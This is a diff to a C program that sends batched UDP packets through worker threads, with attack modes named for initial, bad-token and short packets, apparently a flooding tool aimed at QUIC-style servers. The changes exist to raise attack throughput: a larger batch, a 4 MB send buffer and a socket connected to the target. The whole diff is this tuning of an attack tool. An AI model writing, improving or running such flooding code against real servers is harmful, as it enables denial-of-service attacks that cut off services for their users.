@@ -11,7 +11,7 @@
 #include <time.h>
 #include <unistd.h>
 
-#define BATCH 64
+#define BATCH 128
 
 enum atk_mode { ATK_INITIAL = 0, ATK_BAD_TOKEN = 1, ATK_SHORT = 2 };
 
@@ -39,6 +39,12 @@ static void *worker_fn(void *arg)
     int fd = socket(AF_INET, SOCK_DGRAM, 0);
     if (fd < 0)
         return NULL;
+    int sndbuf = 4 * 1024 * 1024;
+    setsockopt(fd, SOL_SOCKET, SO_SNDBUF, &sndbuf, sizeof(sndbuf));
+    if (connect(fd, (const struct sockaddr *)&w->dst, sizeof(w->dst)) < 0) {
+        close(fd);
+        return NULL;
+    }
 
     size_t pkt_len = (w->mode == ATK_SHORT) ? 64 : 1200;
     uint8_t bufs[BATCH][1200];
@@ -70,8 +76,6 @@ static void *worker_fn(void *arg)
         }
         iov[i].iov_base = bufs[i];
         iov[i].iov_len = pkt_len;
-        msgs[i].msg_hdr.msg_name = &w->dst;
-        msgs[i].msg_hdr.msg_namelen = sizeof(w->dst);
         msgs[i].msg_hdr.msg_iov = &iov[i];
         msgs[i].msg_hdr.msg_iovlen = 1;
     }
